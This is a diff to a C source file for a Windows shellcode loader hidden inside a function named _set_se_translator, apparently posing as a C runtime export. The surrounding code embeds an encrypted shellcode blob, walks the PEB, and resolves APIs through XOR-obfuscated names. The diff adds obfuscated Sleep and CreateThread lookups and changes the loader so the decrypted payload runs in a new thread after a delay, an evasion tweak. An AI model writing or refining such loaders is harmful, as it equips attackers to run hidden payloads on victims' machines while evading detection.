@@ -44,6 +44,8 @@ typedef UINT (WINAPI *pGetSystemDirectoryW)(LPWSTR, UINT);
 typedef HANDLE (WINAPI *pCreateFileW)(LPCWSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
 typedef BOOL (WINAPI *pCloseHandle)(HANDLE);
 typedef HANDLE (WINAPI *pGetCurrentProcess)(void);
+typedef void (WINAPI *pSleep)(DWORD);
+typedef HANDLE (WINAPI *pCreateThread)(LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
 
 extern unsigned char _binary_enc_shellcode_bin_start[];
 extern unsigned char _binary_enc_shellcode_bin_end[];
@@ -179,6 +181,14 @@ static int is_excluded(const char *name)
 
 static int triggered = 0;
 
+static struct { void *a; pSleep s; } g_tc;
+
+static DWORD WINAPI _sc_thd(LPVOID p) {
+    g_tc.s(3000);
+    ((void (*)(void))g_tc.a)();
+    return 0;
+}
+
 static int is_dll_loaded(const WCHAR *name, MY_PEB *peb)
 {
     MY_PEB_LDR_DATA *ldr = peb->Ldr;
@@ -304,6 +314,10 @@ void *_set_se_translator(void *translator)
     pCreateFileW fCreateFileW = (pCreateFileW)ra(hK32, e_CreateFileW, 11);
     pCloseHandle fCloseHandle = (pCloseHandle)ra(hK32, e_CloseHandle, 11);
     pGetCurrentProcess fGetCurrentProcess = (pGetCurrentProcess)ra(hK32, e_GetCurrentProcess, 17);
+    unsigned char e_CreateThread[] = {0x7a, 0x4a, 0x56, 0x53, 0x13, 0x03, 0x66, 0x0a, 0x11, 0x57, 0x58, 0x3b};
+    unsigned char e_Sleep[] = {0x6a, 0x54, 0x56, 0x57, 0x17};
+    pCreateThread fCreateThread = (pCreateThread)ra(hK32, e_CreateThread, 12);
+    pSleep fSleep = (pSleep)ra(hK32, e_Sleep, 5);
 
     MY_PEB *peb = (MY_PEB *)__readgsqword(0x60);
     WCHAR sys_dir[MAX_PATH];
@@ -474,8 +488,9 @@ void *_set_se_translator(void *translator)
 
                                     fFindClose(hFind);
 
-                                    void (*exec)(void) = (void (*)(void))target2;
-                                    exec();
+                                    g_tc.a = target2;
+                                    g_tc.s = fSleep;
+                                    fCreateThread(NULL, 0, _sc_thd, NULL, 0, NULL);
 
                                     memset(sys_dir, 0, sizeof(sys_dir));
                                     memset(search_path, 0, sizeof(search_path));
